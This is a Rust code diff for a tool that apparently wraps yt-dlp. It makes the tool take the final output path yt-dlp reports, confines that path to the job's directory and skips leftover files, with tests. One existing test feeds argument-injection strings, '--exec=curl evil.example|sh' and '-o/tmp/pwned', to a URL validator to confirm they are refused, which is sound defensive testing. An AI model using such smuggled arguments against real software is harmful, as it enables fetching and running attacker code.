@@ -145,6 +145,14 @@ async fn run_download(
         "--no-warnings".into(),
         "--progress-template".into(),
         "PG:%(progress._percent_str)s".into(),
+        // Report where the finished file ended up, after merging, audio
+        // extraction and every other post-processor, so there is nothing to
+        // guess. `--print` implies `--quiet`, so `--progress` keeps the PG:
+        // lines coming; `--no-simulate` makes sure it still downloads.
+        "--print".into(),
+        format!("after_move:{OUTPUT_PREFIX}%(filepath)s"),
+        "--progress".into(),
+        "--no-simulate".into(),
         "-o".into(),
         out_template,
     ];
@@ -176,8 +184,11 @@ async fn run_download(
 
     let state_for_lines = state.clone();
     let id_for_lines = id.clone();
+    let mut reported: Option<String> = None;
     let result = run_with_progress(&mut cmd, |line| {
-        if let Some(rest) = line.strip_prefix("PG:") {
+        if let Some(path) = line.strip_prefix(OUTPUT_PREFIX) {
+            reported = Some(path.to_string());
+        } else if let Some(rest) = line.strip_prefix("PG:") {
             if let Some(pct) = parse_percent(rest) {
                 state_for_lines.update_job(&id_for_lines, |j| {
                     if pct > j.progress {
@@ -190,7 +201,7 @@ async fn run_download(
     .await;
 
     match result {
-        Ok(r) if r.success => match newest_file(&dir) {
+        Ok(r) if r.success => match output_file(&dir, reported.as_deref()) {
             Some(path) => {
                 let name = path
                     .file_name()
@@ -237,12 +248,57 @@ fn parse_percent(s: &str) -> Option<f32> {
     cleaned.parse::<f32>().ok().map(|p| p.clamp(0.0, 100.0))
 }
 
-/// Return the most recently modified regular file in `dir`.
-fn newest_file(dir: &Path) -> Option<PathBuf> {
+/// Marks the line yt-dlp prints with the final path, so it cannot be mistaken
+/// for any other output.
+const OUTPUT_PREFIX: &str = "OUT:";
+
+/// The finished download: the path yt-dlp reported, as long as it is a file
+/// inside the job's directory.
+///
+/// Only when yt-dlp reported nothing (a version without `after_move`) does it
+/// fall back to the newest file, and then it skips the leftovers yt-dlp can
+/// leave next to it: partial downloads, its own state files, thumbnails and
+/// subtitles.
+fn output_file(dir: &Path, reported: Option<&str>) -> Option<PathBuf> {
+    if let Some(path) = reported {
+        let path = PathBuf::from(path.trim());
+        let inside = match (fs::canonicalize(&path), fs::canonicalize(dir)) {
+            (Ok(file), Ok(dir)) => file.starts_with(dir),
+            _ => false,
+        };
+        return (inside && path.is_file()).then_some(path);
+    }
+    tracing::warn!(dir = %dir.display(), "yt-dlp did not report its output; using the newest file");
+    newest_media_file(dir)
+}
+
+fn newest_media_file(dir: &Path) -> Option<PathBuf> {
+    const SIDECARS: &[&str] = &[
+        "part",
+        "ytdl",
+        "temp",
+        "tmp",
+        "jpg",
+        "jpeg",
+        "png",
+        "webp",
+        "vtt",
+        "srt",
+        "ass",
+        "json",
+        "description",
+    ];
     let mut best: Option<(SystemTime, PathBuf)> = None;
     for entry in fs::read_dir(dir).ok()?.flatten() {
         let path = entry.path();
         if !path.is_file() {
+            continue;
+        }
+        let ext = path
+            .extension()
+            .map(|e| e.to_string_lossy().to_lowercase())
+            .unwrap_or_default();
+        if SIDECARS.contains(&ext.as_str()) {
             continue;
         }
         let modified = entry.metadata().ok().and_then(|m| m.modified().ok());
@@ -278,6 +334,46 @@ mod tests {
         // These would otherwise reach yt-dlp's argument parser.
         assert!(!is_supported_url("--exec=curl evil.example|sh"));
         assert!(!is_supported_url("-o/tmp/pwned"));
+    }
+
+    fn scratch() -> PathBuf {
+        let dir = std::env::temp_dir().join(format!("tailor-test-{}", uuid::Uuid::new_v4()));
+        fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    #[test]
+    fn the_reported_path_wins_over_newer_files() {
+        let dir = scratch();
+        let video = dir.join("clip.mp4");
+        fs::write(&video, b"video").unwrap();
+        fs::write(dir.join("clip.webp"), b"thumbnail written later").unwrap();
+        let reported = video.to_string_lossy().into_owned();
+        assert_eq!(output_file(&dir, Some(&reported)), Some(video));
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn a_reported_path_outside_the_job_is_refused() {
+        let dir = scratch();
+        let other = scratch();
+        let elsewhere = other.join("clip.mp4");
+        fs::write(&elsewhere, b"x").unwrap();
+        let reported = elsewhere.to_string_lossy().into_owned();
+        assert_eq!(output_file(&dir, Some(&reported)), None);
+        assert_eq!(output_file(&dir, Some("/nonexistent/clip.mp4")), None);
+        fs::remove_dir_all(&dir).unwrap();
+        fs::remove_dir_all(&other).unwrap();
+    }
+
+    #[test]
+    fn without_a_report_leftovers_are_skipped() {
+        let dir = scratch();
+        fs::write(dir.join("clip.mp4"), b"video").unwrap();
+        fs::write(dir.join("clip.f137.mp4.part"), b"partial").unwrap();
+        fs::write(dir.join("clip.webp"), b"thumbnail").unwrap();
+        assert_eq!(output_file(&dir, None), Some(dir.join("clip.mp4")));
+        fs::remove_dir_all(&dir).unwrap();
     }
 
     #[test]
